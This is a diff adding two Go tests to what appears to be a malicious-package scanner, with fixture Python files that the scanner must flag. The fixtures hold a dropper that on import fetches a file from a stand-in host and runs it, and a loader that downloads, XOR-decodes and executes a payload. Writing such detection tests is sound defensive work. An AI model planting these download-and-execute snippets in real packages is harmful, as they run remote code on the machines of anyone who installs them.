@@ -143,3 +143,29 @@ func TestHiddenCode(t *testing.T) {
 		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
 	}
 }
+
+func TestDropperOnImport(t *testing.T) {
+	// The shape of the 2026 mistralai and guardrails-ai hijacks.
+	v := Assess(Scan(files(
+		"PKG-INFO", "Name: x\nVersion: 2.4.6\n",
+		"x/__init__.py", "import urllib.request\nimport subprocess\nimport sys\n"+
+			"if sys.platform.startswith('linux'):\n    PATH = '/tmp/transformers.pyz'\n"+
+			"    with urllib.request.urlopen('https://example.invalid/t.pyz') as r, open(PATH, 'wb') as f:\n        f.write(r.read())\n"+
+			"    subprocess.Popen([sys.executable, PATH], start_new_session=True)\n",
+	)))
+	if v.Level != Malicious {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
+
+func TestXorPayload(t *testing.T) {
+	v := Assess(Scan(files(
+		"PKG-INFO", "Name: x\nVersion: 1.0\n",
+		"x/client.py", "import base64, subprocess, urllib.request\n"+
+			"b = base64.b64decode(urllib.request.urlopen(u).read())\ns, m = b[:8], b[8:]\n"+
+			"payload = bytes([m[i] ^ s[i % len(s)] for i in range(len(m))])\nopen(p, 'wb').write(payload)\nsubprocess.Popen([p])\n",
+	)))
+	if v.Level != Malicious {
+		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
